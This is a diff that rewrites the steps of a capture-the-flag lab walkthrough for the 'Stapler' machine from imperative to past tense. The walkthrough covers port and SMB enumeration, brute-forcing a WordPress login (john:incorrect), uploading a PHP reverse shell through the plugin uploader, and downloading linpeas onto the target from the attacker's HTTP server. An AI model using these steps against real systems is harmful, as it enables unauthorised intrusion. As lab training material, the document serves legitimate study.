@@ -2,7 +2,7 @@
 
 ## Initial access
 
-Run `autorecon` to enumerate open ports and services:
+Ran `autorecon` to enumerate open ports and services:
 
 ```
 sudo autorecon 192.168.149.148
@@ -66,7 +66,7 @@ Possible usernames: `harry`, `elly`, `john`.
 
 ### SMB enumeration
 
-Run `enum4linux-ng` to enumerate SMB users:
+Ran `enum4linux-ng` to enumerate SMB users:
 
 ```
 enum4linux-ng 192.168.149.148 -A -Gm -R -t 15
@@ -94,9 +94,9 @@ Directory busting on `https://192.168.149.148:12380` reveals:
 - `https://192.168.149.148:12380/admin112233/`
 - `https://192.168.149.148:12380/phpmyadmin/`
 
-Browse to `https://192.168.149.148:12380/blogblog/?p=14`. A post written by John Smith includes the tag "I run this place," suggesting `john` is the admin account.
+Browsed to `https://192.168.149.148:12380/blogblog/?p=14`. A post written by John Smith includes the tag "I run this place," suggesting `john` is the admin account.
 
-Run `wpscan` to enumerate users:
+Ran `wpscan` to enumerate users:
 
 ```
 wpscan --url https://192.168.149.148:12380/blogblog/ -e u --disable-tls-checks
@@ -112,13 +112,13 @@ wpscan --url https://192.168.149.148:12380/blogblog/ --usernames john --password
 [SUCCESS] - john / incorrect
 ```
 
-Login as `john` at `https://192.168.149.148:12380/blogblog/wp-login.php` using `john:incorrect`.
+Logged in as `john` at `https://192.168.149.148:12380/blogblog/wp-login.php` using `john:incorrect`.
 
 Attempt to edit the Hello Dolly plugin with a PHP reverse shell — missing a save button. Attempt to upload a PHP reverse shell via the media uploader — rejected due to file type. Upload the PHP reverse shell with a `.jpg` extension appended — the file is saved but only opens as a JPG.
 
-Upload a PHP reverse shell via the plugin upload page at `https://192.168.149.148:12380/blogblog/wp-admin/update.php?action=upload-plugin`. The hostname is `192.168.149.148`, FTP credentials are `anonymous:anonymous`, and the connection type is FTP.
+Uploaded a PHP reverse shell via the plugin upload page at `https://192.168.149.148:12380/blogblog/wp-admin/update.php?action=upload-plugin`. The hostname is `192.168.149.148`, FTP credentials are `anonymous:anonymous`, and the connection type is FTP.
 
-Browse to `https://192.168.149.148:12380/blogblog/wp-content/uploads/reverse_shell.php` to trigger the reverse shell, caught with `penelope`:
+Browsed to `https://192.168.149.148:12380/blogblog/wp-content/uploads/reverse_shell.php` to trigger the reverse shell, caught with `penelope`:
 
 ```
 www-data@lab-pg-ubuntu16-stapler-242-099:/$ whoami
@@ -187,7 +187,7 @@ Credit: [Mitch Moser — Stapler pt. 1: Root with just Enumeration](https://info
 
 ## Privilege escalation
 
-Upload `linpeas.sh` to the target. On the attacking machine, start a Python HTTP server:
+Uploaded `linpeas.sh` to the target. On the attacking machine, start a Python HTTP server:
 
 ```
 python3 -m http.server 9001
@@ -199,7 +199,7 @@ On the target, download the script:
 www-data@lab-pg-ubuntu16-stapler-242-099:/tmp$ wget http://192.168.45.189:9001/linpeas.sh
 ```
 
-Run `linpeas.sh` to enumerate privilege escalation vectors:
+Ran `linpeas.sh` to enumerate privilege escalation vectors:
 
 ```
 www-data@lab-pg-ubuntu16-stapler-242-099:/tmp$ chmod +x linpeas.sh
